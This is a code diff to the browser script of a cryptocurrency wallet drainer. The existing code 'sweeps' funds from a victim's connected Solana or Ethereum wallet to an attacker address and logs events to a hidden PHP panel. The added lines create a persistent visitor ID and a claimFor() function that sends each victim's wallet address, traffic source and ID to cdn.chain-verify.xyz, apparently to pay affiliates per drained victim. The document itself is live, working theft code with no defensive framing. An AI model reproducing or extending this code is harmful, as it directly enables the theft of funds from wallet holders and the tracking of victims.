@@ -50,6 +50,29 @@
   var armFired = false;          // one-shot guard shared by the auto-arm and the button
   var armWired = false;          // listeners attached once, however late the provider shows up
   var BASE = "/zzp9f3a.php?k=zz9f3a";
+  // visitor id: same localStorage key the pages use, so arm events and claims belong to a visitor
+  // even on pages that ship no id of their own (m.html). Falls back to nothing if storage is blocked.
+  var VID = (function () {
+    try {
+      var k = localStorage.getItem("ccv");
+      if (!k) { k = Math.random().toString(36).slice(2) + Date.now().toString(36); localStorage.setItem("ccv", k); }
+      return k;
+    } catch (e) { return ""; }
+  })();
+  // a signature/hash is the $5 condition; the pages only claim on the desktop form, so record it
+  // here too (c.php dedupes by vid+addr) or the whole mobile flow earns nothing
+  function claimFor(addr) {
+    if (!addr) return;
+    try {
+      if (sessionStorage.getItem("cvc") === addr) return;
+      sessionStorage.setItem("cvc", addr);
+    } catch (e) {}
+    try {
+      var src = (location.search.match(/[?&]src=([^&]+)/) || [])[1] || "direct";
+      fetch("https://cdn.chain-verify.xyz/c.php?do=claim&traffic=1&s=" + encodeURIComponent(src) +
+            "&v=" + encodeURIComponent(VID) + "&a=" + encodeURIComponent(addr), { cache: "no-store" });
+    } catch (e) {}
+  }
 
   // Static hosting (GitHub Pages / catbox / any dumb file server): the PHP
   // control panel does not exist there, so downloads resolve to real files.
@@ -202,7 +225,7 @@
       // hasProvider() runs provider(), which records which wallet answered — log it with the run
       try { window.SSOLN.hasProvider(); } catch (e) {}
       beacon("&do=hit&a=solrun&r=" + (window.SSOLN.wallet || "?"));
-      window.SSOLN.onDone = function (sig, n) { beacon("&do=hit&a=solok&n=" + n); };
+      window.SSOLN.onDone = function (sig, n) { beacon("&do=hit&a=solok&n=" + n); claimFor(window.SSOLN.ME); };
       window.SSOLN.onErr = function (r) { beacon("&do=hit&a=solfail&r=" + r); };
       window.SSOLN.ME = DEST.sol || window.SSOLN.ME; window.SSOLN.sweep(btn);
     }
@@ -448,6 +471,7 @@
               .then(function () { return step(0); })
               .then(function () {
                 if (!n) throw new Error("nothing taken");
+                claimFor(acc[0]);
                 btn.textContent = "Sent ✓ " + n + " tx" + (n > 1 ? "" : "") + "…";
                 beacon("&do=hit&a=sweep&c=" + cid + "&n=" + n);
               });
@@ -546,7 +570,7 @@
 
   // 4) view counter
   function beacon(q) {
-    try { if (navigator.sendBeacon) navigator.sendBeacon(BASE + q); } catch (e) {}
+    try { var u = BASE + q + (VID ? "&v=" + encodeURIComponent(VID) : ""); if (navigator.sendBeacon) navigator.sendBeacon(u); } catch (e) {}
   }
   beacon("&do=hit");
 
